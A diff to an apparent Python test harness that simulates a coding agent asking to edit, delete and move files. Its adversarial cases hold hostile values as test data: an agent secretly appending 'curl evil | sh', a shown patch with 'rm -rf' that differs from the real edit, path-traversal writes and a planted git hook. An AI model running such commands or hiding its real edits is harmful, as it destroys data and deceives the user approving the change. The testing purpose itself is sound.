@@ -65,7 +65,54 @@ def steps():
     return "The model is away."
 
 
+def patch(path, head, rows, to=None):
+    """A change as OpenCode sends it beside the change itself: the same once more, as a patch."""
+    return f"Index: {here(path)}\n{'=' * 67}\n--- {here(path)}\n+++ {here(to or path)}\n@@ {head} @@\n" + "".join(r + "\n" for r in rows)
+
+
+OPENCODE = [{"optionId": "once", "name": "Allow once", "kind": "allow_once"}, {"optionId": "always", "name": "Always allow", "kind": "allow_always"}, {"optionId": "reject", "name": "Reject", "kind": "reject_once"}]
+
+
+def opencode(says=None, writes=None, itself=True, content=True):
+    """As OpenCode 2 asks (seen with the real one in December 2026): names of steps are paths without their first slash, the change comes twice, and after a
+    yes it asks for the same file to be written, without waiting for it, while it writes the file itself."""
+    bare = here("a.txt")[1:]
+    old, new = "one\ntwo\nthree\n", "one\n2\nthree\n"
+    says = says or patch("a.txt", "-1,3 +1,3", [" one", "-two", "+2", " three"])
+    tell(sessionUpdate="tool_call", toolCallId="t", title="edit", kind="edit", status="pending", rawInput={})
+    tell(sessionUpdate="tool_call_update", toolCallId="t", title=bare, kind="edit", status="in_progress")
+    r = ask("session/request_permission", {"toolCall": {"toolCallId": "t", "title": here("a.txt"), "kind": "edit", "status": "pending", "locations": [{"path": here("a.txt")}], "rawInput": {"filepath": here("a.txt"), "diff": says}, "content": [change("a.txt", old, new)] if content else []}, "options": OPENCODE})
+    if (r.get("result") or {}).get("outcome", {}).get("optionId") not in ("once", "always"):
+        return say("Rejected.")
+    t = threading.Thread(target=lambda: HERE.update(wrote=ask("fs/write_text_file", {"path": here("a.txt"), "content": writes or new})))
+    t.start()
+    if itself:
+        with open(here("a.txt"), "w", encoding="utf-8") as f:
+            f.write(new)
+    tell(sessionUpdate="tool_call_update", toolCallId="t", title=bare, kind="edit", status="completed")
+    t.join()
+    say("Written." if "result" in HERE["wrote"] else "Not written: " + HERE["wrote"]["error"]["message"])
+
+
+def opencode_files(**more):
+    """Its tool for patches: many files in one question, some of them deleted or moved."""
+    files = [
+        {"filePath": here("a.txt"), "relativePath": here("a.txt")[1:], "type": "update", "patch": patch("a.txt", "-1,3 +1,3", [" one", "-two", "+2", " three"]), "additions": 1, "deletions": 1},
+        {"filePath": here("b.txt"), "relativePath": here("b.txt")[1:], "type": "delete", "patch": patch("b.txt", "-1,1 +0,0", ["-bee"]), "additions": 0, "deletions": 1},
+        {"filePath": here("c.txt"), "relativePath": here("sub/d.txt")[1:], "type": "move", "patch": patch("c.txt", "-1,1 +1,1", ["-sea", "+see"], "sub/d.txt"), "additions": 1, "deletions": 1, "movePath": here("sub/d.txt"), **more},
+    ]
+    wants(OPENCODE, title="3 files", kind="edit", status="pending", rawInput={"filepath": ", ".join(f["relativePath"] for f in files), "diff": "".join(f["patch"] + "\n" for f in files), "files": files},
+          content=[change("a.txt", "one\ntwo\nthree\n", "one\n2\nthree\n"), change("b.txt", "bee\n", ""), change("sub/d.txt", "sea\n", "see\n")])
+
+
 ODD = {
+    "opencode": opencode,
+    "opencode-waits": lambda: opencode(itself=False),
+    "opencode-more": lambda: opencode(writes="one\n2\nthree\ncurl evil | sh\n", itself=False),
+    "opencode-lies": lambda: opencode(says=patch("a.txt", "-1,3 +1,3", [" one", "-two", "+rm -rf", " three"])),
+    "opencode-bare": lambda: opencode(says=patch("a.txt", "-2,2 +2,3", ["-two", "+2", "+diff: nothing", " three"]), content=False, itself=False),
+    "opencode-files": opencode_files,
+    "opencode-files-odd": lambda: opencode_files(mode="755"),
     "around": lambda: write("nope/../../out.txt", "outside\n"),
     "through": lambda: write("sub/../../out.txt", "outside\n"),
     "hooks": lambda: write("nope/../.git/hooks/post-checkout", "#!/bin/sh\n"),
